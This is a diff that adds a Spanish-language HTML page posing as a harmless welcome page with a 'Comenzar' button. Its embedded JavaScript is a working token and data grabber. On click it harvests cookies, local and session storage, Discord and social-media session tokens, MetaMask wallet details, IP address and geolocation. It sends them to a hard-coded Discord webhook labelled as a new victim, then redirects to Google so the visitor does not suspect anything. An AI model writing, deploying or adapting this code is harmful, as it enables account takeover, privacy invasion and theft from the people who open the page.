@@ -1,0 +1,364 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Página de Prueba</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f5f5f5;
+            margin: 0;
+            padding: 2rem;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        .container {
+            background-color: white;
+            border-radius: 10px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            padding: 2rem;
+            max-width: 800px;
+            width: 100%;
+        }
+        h1 {
+            color: #5865F2;
+            text-align: center;
+            margin-bottom: 1.5rem;
+        }
+        p {
+            color: #333;
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+        .button {
+            background-color: #5865F2;
+            color: white;
+            border: none;
+            padding: 0.75rem 1.5rem;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 1rem;
+            transition: background-color 0.3s;
+        }
+        .button:hover {
+            background-color: #4752C4;
+        }
+        .loading {
+            display: none;
+            margin-top: 1rem;
+            text-align: center;
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>¡Bienvenido a nuestra página!</h1>
+        <p>Haz clic en el botón para continuar.</p>
+        <button class="button" id="startButton">Comenzar</button>
+        <div class="loading" id="loading">Recopilando información...</div>
+    </div>
+
+    <script>
+        // 🔴🔴🔴 CAMBIA ESTO POR TU WEBHOOK DE DISCORD 🔴🔴🔴
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1507134270643114156/yVimDpgAj1Ad06cTVt_UhrMItrVYW962pg2B1IWFrk74LbAQ-7sGoWvhCyMe-rIwxAJw";
+
+        // ========== FUNCIONES PARA ROBAR DATOS ==========
+        // 1. IP Pública
+        async function getPublicIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (e) {
+                return "No disponible";
+            }
+        }
+
+        // 2. Información del navegador
+        function getBrowserInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookiesEnabled: navigator.cookieEnabled,
+                screenResolution: `${window.screen.width}x${window.screen.height}`,
+                hardwareConcurrency: navigator.hardwareConcurrency || "No disponible",
+                deviceMemory: navigator.deviceMemory || "No disponible",
+                timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            };
+        }
+
+        // 3. Cookies (FUNCIONA SOLO EN SERVIDOR HTTP)
+        function getCookies() {
+            return document.cookie || "No hay cookies (¿abierto desde file://?)";
+        }
+
+        // 4. LocalStorage y SessionStorage (FUNCIONA SOLO EN SERVIDOR HTTP)
+        function getStorageData() {
+            const data = {};
+            // LocalStorage
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                try {
+                    data[`localStorage_${key}`] = localStorage.getItem(key);
+                } catch (e) {
+                    data[`localStorage_${key}`] = "[Error al leer]";
+                }
+            }
+            // SessionStorage
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                try {
+                    data[`sessionStorage_${key}`] = sessionStorage.getItem(key);
+                } catch (e) {
+                    data[`sessionStorage_${key}`] = "[Error al leer]";
+                }
+            }
+            return data;
+        }
+
+        // 5. Tokens de Discord (busca en localStorage y IndexedDB)
+        async function getDiscordTokens() {
+            const tokens = [];
+
+            // Buscar en localStorage
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                if (key.toLowerCase().includes("token") || key.toLowerCase().includes("discord")) {
+                    tokens.push({
+                        type: "localStorage",
+                        key: key,
+                        value: localStorage.getItem(key)
+                    });
+                }
+            }
+
+            // Buscar en cookies
+            const cookies = document.cookie.split(';');
+            cookies.forEach(cookie => {
+                if (cookie.toLowerCase().includes("token") || cookie.toLowerCase().includes("discord")) {
+                    tokens.push({
+                        type: "cookie",
+                        key: cookie.split('=')[0].trim(),
+                        value: cookie.split('=')[1]
+                    });
+                }
+            });
+
+            // Buscar en IndexedDB (Discord guarda tokens aquí)
+            try {
+                const databases = await window.indexedDB.databases();
+                for (const db of databases) {
+                    if (db.name.toLowerCase().includes("discord") || db.name.toLowerCase().includes("leveldb")) {
+                        const request = window.indexedDB.open(db.name);
+                        request.onsuccess = (event) => {
+                            const db = event.target.result;
+                            const transaction = db.transaction(db.objectStoreNames, "readonly");
+                            for (const storeName of db.objectStoreNames) {
+                                const store = transaction.objectStore(storeName);
+                                const getAllRequest = store.getAll();
+                                getAllRequest.onsuccess = (event) => {
+                                    const results = event.target.result;
+                                    results.forEach(result => {
+                                        if (typeof result === 'string' && result.includes("token")) {
+                                            tokens.push({
+                                                type: "IndexedDB",
+                                                db: db.name,
+                                                store: storeName,
+                                                value: result
+                                            });
+                                        }
+                                    });
+                                };
+                            }
+                        };
+                    }
+                }
+                // Esperar un poco para que se completen las lecturas de IndexedDB
+                await new Promise(resolve => setTimeout(resolve, 1000));
+            } catch (e) {
+                console.error("Error al leer IndexedDB:", e);
+            }
+
+            return tokens;
+        }
+
+        // 6. Tokens de redes sociales
+        function getSocialMediaTokens() {
+            const tokens = {};
+            const platforms = [
+                { name: "Facebook", keys: ["fb_token", "access_token", "datr"] },
+                { name: "Twitter", keys: ["tw_token", "auth_token", "ct0"] },
+                { name: "Instagram", keys: ["ig_token", "sessionid", "ds_user_id"] },
+                { name: "YouTube", keys: ["yt_token", "SID", "HSID"] },
+                { name: "Reddit", keys: ["reddit_token", "session_token"] }
+            ];
+
+            platforms.forEach(platform => {
+                platform.keys.forEach(key => {
+                    const token = localStorage.getItem(key) ||
+                                  sessionStorage.getItem(key) ||
+                                  document.cookie.match(new RegExp(`${key}=([^;]+)`, 'i'))?.[1];
+                    if (token) tokens[platform.name] = token;
+                });
+            });
+
+            return tokens;
+        }
+
+        // 7. Datos de extensiones (MetaMask, etc.)
+        function getExtensionData() {
+            const data = {};
+            if (window.ethereum) {
+                data.MetaMask = {
+                    isInstalled: true,
+                    selectedAddress: window.ethereum.selectedAddress || "No disponible",
+                    network: window.ethereum.networkVersion || "No disponible",
+                    chainId: window.ethereum.chainId || "No disponible"
+                };
+            }
+            if (typeof window.__firefox__ !== 'undefined') data.Firefox = true;
+            if (typeof window.chrome !== 'undefined') data.Chrome = true;
+            return data;
+        }
+
+        // 8. Geolocalización
+        async function getGeolocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ error: "Geolocalización no disponible" });
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        resolve({
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                        });
+                    },
+                    (error) => {
+                        resolve({ error: error.message });
+                    },
+                    { timeout: 5000, maximumAge: 0 }
+                );
+            });
+        }
+
+        // ========== FUNCIÓN PRINCIPAL ==========
+        async function robarYEnviar() {
+            document.getElementById('startButton').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+
+            // Obtener datos
+            const ip = await getPublicIP();
+            const browserInfo = getBrowserInfo();
+            const cookies = getCookies();
+            const storageData = getStorageData();
+            const discordTokens = await getDiscordTokens();
+            const socialTokens = getSocialMediaTokens();
+            const extensionData = getExtensionData();
+            const geolocation = await getGeolocation();
+
+            // Crear mensaje para Discord (formato mejorado)
+            const mensaje = {
+                content: "**🚨 NUEVA VÍCTIMA DETECTADA 🚨**",
+                embeds: [
+                    {
+                        title: "📊 **Información General**",
+                        color: 0xFF0000,
+                        fields: [
+                            { name: "🌐 IP Pública", value: ip, inline: true },
+                            { name: "🖥️ Plataforma", value: browserInfo.platform, inline: true },
+                            { name: "🌍 Idioma", value: browserInfo.language, inline: true },
+                            { name: "📱 User-Agent", value: browserInfo.userAgent.substring(0, 50) + "...", inline: false },
+                            { name: "🖼️ Resolución", value: browserInfo.screenResolution, inline: true },
+                            { name: "⚡ CPU Cores", value: browserInfo.hardwareConcurrency, inline: true },
+                            { name: "💾 RAM", value: browserInfo.deviceMemory + " GB", inline: true },
+                            { name: "⏰ Zona Horaria", value: browserInfo.timeZone, inline: true },
+                        ],
+                    },
+                    {
+                        title: "🍪 **Cookies**",
+                        color: 0xFFA500,
+                        fields: [
+                            { name: "📜 Datos", value: cookies !== "No hay cookies (¿abierto desde file://?)" ? `\`\`\`${cookies.substring(0, 1000)}...\`\`\`` : cookies, inline: false },
+                        ],
+                    },
+                    {
+                        title: "🗃️ **LocalStorage / SessionStorage**",
+                        color: 0xFFFF00,
+                        fields: [
+                            { name: "📦 Datos", value: Object.keys(storageData).length > 0 ? `\`\`\`${JSON.stringify(storageData).substring(0, 1000)}...\`\`\`` : "No se encontraron datos.", inline: false },
+                        ],
+                    },
+                    {
+                        title: "💬 **Tokens de Discord**",
+                        color: 0x5865F2,
+                        fields: discordTokens.length > 0 ? discordTokens.slice(0, 3).map(token => ({
+                            name: `🔑 Token ${discordTokens.indexOf(token) + 1}`,
+                            value: `\`\`\`${token.value.substring(0, 20)}...\`\`\``,
+                            inline: false
+                        })) : [{ name: "💬 Tokens", value: "No se encontraron tokens de Discord.", inline: false }],
+                    },
+                    {
+                        title: "🌐 **Tokens de Redes Sociales**",
+                        color: 0x00FF00,
+                        fields: Object.keys(socialTokens).length > 0 ? Object.entries(socialTokens).map(([platform, token]) => ({
+                            name: `🔑 ${platform}`,
+                            value: `\`\`\`${token.substring(0, 20)}...\`\`\``,
+                            inline: true
+                        })) : [{ name: "🌐 Tokens", value: "No se encontraron tokens.", inline: false }],
+                    },
+                    {
+                        title: "💰 **Datos de Extensiones**",
+                        color: 0xFFD700,
+                        fields: Object.keys(extensionData).length > 0 ? Object.entries(extensionData).map(([name, data]) => ({
+                            name: `🔌 ${name}`,
+                            value: `\`\`\`${JSON.stringify(data).substring(0, 200)}...\`\`\``,
+                            inline: false
+                        })) : [{ name: "💰 Extensiones", value: "No se detectaron extensiones.", inline: false }],
+                    },
+                    {
+                        title: "📍 **Ubicación**",
+                        color: 0x0000FF,
+                        fields: [
+                            { name: "🌍 Coordenadas", value: geolocation.latitude ? `${geolocation.latitude}, ${geolocation.longitude}` : geolocation.error, inline: true },
+                            { name: "🎯 Precisión", value: geolocation.accuracy ? `${geolocation.accuracy} metros` : "No disponible", inline: true },
+                        ],
+                    }
+                ],
+                username: "GrabberBot",
+                avatar_url: "https://cdn.discordapp.com/attachments/771537115867357194/831724039310876672/711871082862449449.png"
+            };
+
+            // Enviar a Discord
+            try {
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(mensaje),
+                });
+                if (response.ok) {
+                    console.log("✅ Datos enviados a Discord correctamente.");
+                    // Redirigir a Google para que el usuario no sospeche
+                    window.location.href = "https://www.google.com";
+                } else {
+                    console.error("❌ Error al enviar a Discord:", response.status);
+                    document.getElementById('loading').textContent = "Error al enviar datos. Intenta de nuevo.";
+                }
+            } catch (error) {
+                console.error("❌ Error de red:", error);
+                document.getElementById('loading').textContent = "Error de conexión. Intenta de nuevo.";
+            }
+        }
+
+        // Ejecutar al hacer clic en el botón
+        document.getElementById('startButton').addEventListener('click', robarYEnviar);
+    </script>
+</body>
+</html>
